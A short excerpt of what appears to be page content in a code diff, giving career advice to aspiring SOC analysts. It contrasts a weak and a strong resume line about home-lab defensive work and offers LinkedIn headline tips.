+          { code: "# weak\nCompleted SOC analyst course. Learned Splunk, Wazuh, MITRE ATT&CK.\n\n# strong\nBuilt a home SOC: Splunk and Wazuh on three VMs, Sysmon and auditd shipped\nin, 14 custom detections mapped to ATT&CK. Investigated a full intrusion on\nSplunk BOTS v3 and produced a timeline, root cause and containment plan.\nRan a three-hour timed incident exercise on a staged intrusion and wrote the\ndetection for the one behaviour my rules missed." },
           { p: "Same facts, different claim. The second one says you have done the work and can describe it. Link the portfolio page at the top; recruiters click it more often than they read the second page." },
           { p: "On LinkedIn, put the tools you have actually used in the headline, not 'aspiring SOC analyst'. Aspiring is what everyone writes; 'Splunk, Wazuh, Sysmon, ATT&CK, home lab' is what gets past a keyword search." }
         ]),
